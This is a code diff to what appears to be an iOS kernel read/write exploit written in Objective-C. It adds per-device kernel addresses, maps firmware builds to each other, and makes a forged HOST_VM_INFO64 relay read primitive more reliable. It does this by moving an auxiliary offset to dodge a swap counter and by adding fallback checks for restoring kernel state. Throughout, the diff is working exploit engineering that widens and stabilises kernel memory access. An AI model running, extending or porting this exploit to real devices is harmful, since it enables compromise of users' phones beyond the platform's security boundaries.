@@ -218,12 +218,10 @@ static const KRWSocketTarget kSocketTargets[] = {
     {"ipad16,1-24B156", 0xfffffff00b4642e8ULL,
      0xfffffff007d9b8c8ULL, 0xfffffff007d9b8d0ULL,
      0xfffffff00b424478ULL},
-    // SE references: proc_find at 0xfffffff00a665d84, physical lookup at
-    // 0xfffffff00a9886f4/0xfffffff00a988708, and sbappendstream at
-    // 0xfffffff00a6edbcc.
-    {"iphone12,8-24B156", 0xfffffff00acff058ULL,
-     0xfffffff007c631b8ULL, 0xfffffff007c631c0ULL,
-     0xfffffff00acc0038ULL},
+    // The iPhone12,8 row (hash 0xfffffff00acff058, aperture
+    // 0xfffffff007c631b8/c0, debug 0xfffffff00acc0038) is not listed: it was
+    // derived statically and never completed on SE hardware (issue #92), so
+    // the SE takes the same per-read route as iPhone12,1.
 };
 
 static const KRWSocketTarget *SocketTargetForProfile(
@@ -397,6 +395,20 @@ static NSString *SysctlString(const char *name) {
     while (size && bytes[size - 1] == 0) --size;
     return [[NSString alloc] initWithBytes:bytes length:size
                                   encoding:NSUTF8StringEncoding];
+}
+
+// Builds that ship the same kernel as another build are treated as that
+// build: the profile, the kernelcache download and the caches all key on it.
+// 24A94232 (iPhone Duo, 27.1) has no firmware listed anywhere; its kernel is
+// the one in 24A94425. The KASLR step still refuses a kernelcache whose
+// version string is not the running kernel's.
+static NSString *RunningBuild(void) {
+    NSString *build = SysctlString("kern.osversion");
+    if ([build isEqualToString:@"24A94232"]) return @"24A94425";
+    // 24A427 is the 27.0 build preinstalled on the iPhone 19 line; only
+    // 24A437 was published for those devices.
+    if ([build isEqualToString:@"24A427"]) return @"24A437";
+    return build;
 }
 
 static NSData *HostVMInfo64Copy(NSUInteger calls,
@@ -805,7 +817,31 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
         [left isEqualToData:right];
 }
 
+// Up to five differing qwords, "+0xa0:old>new", for the failure text: a
+// screenshot of the alert is usually the only report there is.
+static NSString *RelayDiff(NSData *before, NSData *after) {
+    if (!before || !after) return @"snapshot missing";
+    NSMutableArray<NSString *> *parts = [NSMutableArray array];
+    NSUInteger length = MIN(before.length, after.length);
+    NSUInteger differing = 0;
+    for (NSUInteger offset = 0; offset + 8 <= length; offset += 8) {
+        uint64_t old = Read64(before, offset), now = Read64(after, offset);
+        if (old == now) continue;
+        if (++differing <= 5) {
+            [parts addObject:[NSString stringWithFormat:@"+0x%lx:%llx>%llx",
+                (unsigned long)offset, old, now]];
+        }
+    }
+    if (before.length != after.length) {
+        [parts addObject:[NSString stringWithFormat:@"size %lu/%lu",
+            (unsigned long)before.length, (unsigned long)after.length]];
+    }
+    return [NSString stringWithFormat:@"%lu qwords differ %@",
+        (unsigned long)differing, [parts componentsJoinedByString:@" "]];
+}
+
 @interface KRWContext () {
+    NSString *_restoreDiff;
     krw_log_block_t _logger;
     NSMutableArray<NSString *> *_transcript;
     KRWTransport *_transport;
@@ -841,6 +877,9 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     NSString *_kernelcacheFailure;
     BOOL _zeroRedirectScratchReady;
     BOOL _readContextReady;
+    // Offset of the H11 read carrier's aux block inside the HOST_VM_INFO64
+    // relay; its admission count is the 32-bit word at this + 0x48.
+    uint64_t _h12AuxRelayOffset;
     uint64_t _readContextEnvelope;
     BOOL _bootstrapRestoreOnly;
     BOOL _allowCompletedExactLoad;
@@ -1094,7 +1133,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 - (NSString *)targetIdentifier {
     if (_profile) return KRWTargetProfileName(_profile);
     return KRWTargetIdentifier(SysctlString("hw.machine") ?: @"",
-                               SysctlString("kern.osversion") ?: @"");
+                               RunningBuild() ?: @"");
 }
 
 - (BOOL)copyProcessLayout:(KRWProcessLayout *)layout {
@@ -1668,7 +1707,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (self.ready) return YES;
     self.staged = NO;
     NSString *machine = SysctlString("hw.machine") ?: @"";
-    NSString *build = SysctlString("kern.osversion") ?: @"";
+    NSString *build = RunningBuild() ?: @"";
     if (!_profile &&
         ![self selectProfileForMachine:machine build:build error:error]) {
         return NO;
@@ -3594,8 +3633,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                    self.slide, &relay) ||
             __builtin_add_overflow(relay, _profile->hostVMInfo64Size,
                                    &relayEnd) ||
-            __builtin_add_overflow(relay, 0x28ULL, &aux) ||
-            aux + 0x4c > relayEnd) {
+            __builtin_add_overflow(relay, [self h12AuxRelayOffset], &aux) ||
+            aux + 0xb0 > relayEnd) {
             return [self fail:@"H11 read-gate relay is outside HOST_VM_INFO64"
                              code:31 error:error];
         }
@@ -3744,6 +3783,34 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+// The H11 consumer takes its admission count from aux + 0x48 and expects
+// aux + 0xa0/+0xa8 to be zero. With aux at relay + 0x28 the count is the low
+// half of vm_statistics64.swapins (relay + 0x70), which stops being small on
+// a device that has swapped in more than 0x100 pages since boot (the 3 GB
+// iPhone SE does within minutes), and every read then fails with "H11
+// read-gate count exceeds 0x100". At relay + 0x2c the count is the high half
+// of swapins, zero for any reachable page count, and the two zero fields
+// fall inside the MTE tag-storage counters (+0xc8..+0xdf), which stay zero
+// on A13. The offset is chosen once, before the aux link is written, and
+// only moves off the tested 0x28 when the device has already swapped.
+- (uint64_t)h12AuxRelayOffset {
+    if (_h12AuxRelayOffset) return _h12AuxRelayOffset;
+    _h12AuxRelayOffset = 0x28;
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
+    NSData *snapshot = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+    if (snapshot.length >= 0xe0) {
+        uint64_t swapins = Read64(snapshot, 0x70);
+        BOOL altZero = Read32(snapshot, 0x74) == 0 &&
+            Read64(snapshot, 0xcc) == 0 && Read64(snapshot, 0xd4) == 0;
+        if (swapins > 0x40 && altZero) _h12AuxRelayOffset = 0x2c;
+        [self emit:[NSString stringWithFormat:
+            @"H12_AUX swapins=%@ alt_zero=%d aux_offset=0x%llx",
+            Hex64(swapins), altZero, _h12AuxRelayOffset]];
+    }
+    return _h12AuxRelayOffset;
+}
+
 - (BOOL)read64AtAddress:(uint64_t)address
                    value:(uint64_t *)value
                    error:(NSError **)error {
@@ -3871,10 +3938,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // aux at the owned relay's naturally zero +0x70 word, which is part
         // of the stable HOST_VM_INFO64 snapshot, rather than relying on an
         // unobservable write into the forged context.
-        uint32_t gateCount = Read32(relayBefore, 0x70);
+        uint64_t auxOffset = [self h12AuxRelayOffset];
+        uint32_t gateCount = Read32(relayBefore, auxOffset + 0x48);
         [self emit:[NSString stringWithFormat:
             @"H12_COUNT relay=%@ aux=%@ count=0x%08x accepted=%d",
-            Hex64(relay), Hex64(relay + 0x28), gateCount,
+            Hex64(relay), Hex64(relay + auxOffset), gateCount,
             gateCount <= 0x100]];
         if (gateCount > 0x100) {
             NSError *ignored = nil;
@@ -3991,6 +4059,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t restoreStart = mach_absolute_time();
     NSData *relayRestored = nil;
     BOOL restoreVerified = NO;
+    BOOL refreshVerify = NO;
     BOOL resetCurrent = YES;
     BOOL resetLast = YES;
     BOOL controlsRearmed = NO;
@@ -4108,10 +4177,27 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     restoreVerified]];
             }
         }
+        // The exact comparison assumes nothing but this read wrote the
+        // relay. The older ANE families (A13-A15 reports on 27.0.1, all
+        // "relay exact-restore verification failed") republish their own
+        // bookkeeping into +0xa0/+0xa8/+0xc0 during the restore loads, as the
+        // native H12 carrier does. When the exact comparison fails, fall back
+        // to the check H12 uses: rearm the cache, let it rebuild, freeze it
+        // and require two identical snapshots.
+        _restoreDiff = (restoreIssued && !restoreVerified) ?
+            [@"exact: " stringByAppendingString:
+                RelayDiff(relayBefore, relayRestored)] : nil;
+        refreshVerify = h12NativeReadCarrier ||
+            (restoreIssued && relayRestored && !restoreVerified);
+        if (refreshVerify && !h12NativeReadCarrier) {
+            [self emit:[NSString stringWithFormat:
+                @"KREAD RESTORE_FALLBACK profile=%s exact comparison failed; "
+                @"verifying by refresh", _profile->identifier]];
+        }
         resetCurrent = [self zero64AtAddress:control + 8
                                         error:&resetCurrentError];
         resetLast = [self zero64AtAddress:control error:&resetLastError];
-        if (h12NativeReadCarrier && resetCurrent && resetLast) {
+        if (refreshVerify && resetCurrent && resetLast) {
             // H12's successful native zero program can finish publishing
             // parser bookkeeping after loadModelData returns. Do not sample
             // the rearmed cache in that completion window.
@@ -4121,7 +4207,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         NSData *relayRearmed = resetCurrent && resetLast ?
             HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
         controlsRearmed = relayRearmed != nil;
-        if (h12NativeReadCarrier && relayRearmed) {
+        if (refreshVerify && relayRearmed) {
             // The composed restore loads themselves publish fresh H11
             // bookkeeping into +0xa0/+0xa8/+0xc0.  Those words therefore
             // cannot equal the frozen pre-read snapshot.  Resetting the
@@ -4141,6 +4227,15 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             restoreVerified = refreshFreezeCurrent && relayRearmedCheck &&
                 RelayBytesEqual(relayRearmed, relayRearmedCheck,
                                 _profile->hostVMInfo64Size);
+            if (!restoreVerified) {
+                _restoreDiff = [NSString stringWithFormat:
+                    @"%@; refresh: freeze=%d/%d %@", _restoreDiff ?: @"-",
+                    refreshFreezeLast, refreshFreezeCurrent,
+                    relayRearmedCheck ?
+                        RelayDiff(relayRearmed, relayRearmedCheck) :
+                        (refreshFreezeError.localizedDescription ?:
+                            @"no snapshot")];
+            }
             if (relayRearmedCheck) relayRestored = relayRearmedCheck;
 
             // Leave the shared cache in its normal, unfrozen state even when
@@ -4165,6 +4260,29 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 controlsRearmed]];
         }
     }
+    if (!_readPrimeOnly && refreshVerify && !h12NativeReadCarrier &&
+        !restoreVerified && resetCurrent && resetLast) {
+        // Last resort, the check the prime-only mode already relies on: with
+        // both controls cleared the kernel recomputes the cache on its own
+        // after the one-second window. If a fresh query no longer shows what
+        // the read left behind, the relay is back under the kernel's control.
+        usleep(1250 * 1000);
+        NSData *natural = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+        if (natural && relayAfter) {
+            for (NSUInteger i = 0;
+                 i < sizeof(restoreOffsets) / sizeof(restoreOffsets[0]); ++i) {
+                if (Read64(natural, restoreOffsets[i]) !=
+                    Read64(relayAfter, restoreOffsets[i])) {
+                    restoreVerified = YES;
+                    break;
+                }
+            }
+        }
+        controlsRearmed = controlsRearmed || natural != nil;
+        [self emit:[NSString stringWithFormat:
+            @"KREAD RESTORE_NATURAL profile=%s verified=%d detail=%@",
+            _profile->identifier, restoreVerified, _restoreDiff ?: @"-"]];
+    }
     uint64_t restoreMs = ElapsedMilliseconds(restoreStart);
     BOOL restoredSaved = relayRestored && DurableWriteData(
         [self relayArtifactURL:@"krw-relay-restored.bin"], relayRestored);
@@ -4174,7 +4292,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         Hex64(decoded), relayAfter ? Read32(relayAfter, 0x48) : 0,
         relayAfter ? Read32(relayAfter, 0x90) : 0, afterSaved,
         _readPrimeOnly ? @"natural-refresh" :
-            (h12NativeReadCarrier ? @"refresh-verified" : @"exact"),
+            (refreshVerify ? @"refresh-verified" : @"exact"),
         restoreIssued, restoreVerified, restoredSaved, controlsRearmed,
         carrierMs, restoreMs, ElapsedMilliseconds(readStart)]];
 
@@ -4188,7 +4306,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (!restoreVerified) {
         return [self fail:_readPrimeOnly ?
             @"relay natural-refresh verification failed" :
-            @"relay exact-restore verification failed"
+            [NSString stringWithFormat:
+                @"relay exact-restore verification failed [observed=%@ "
+                @"rearmed=%d/%d/%d; %@]", Hex64(decoded), resetCurrent,
+                resetLast, controlsRearmed, _restoreDiff ?: @"no diff"]
                          code:39 error:error];
     }
     if (!resetCurrent || !resetLast || !controlsRearmed) {
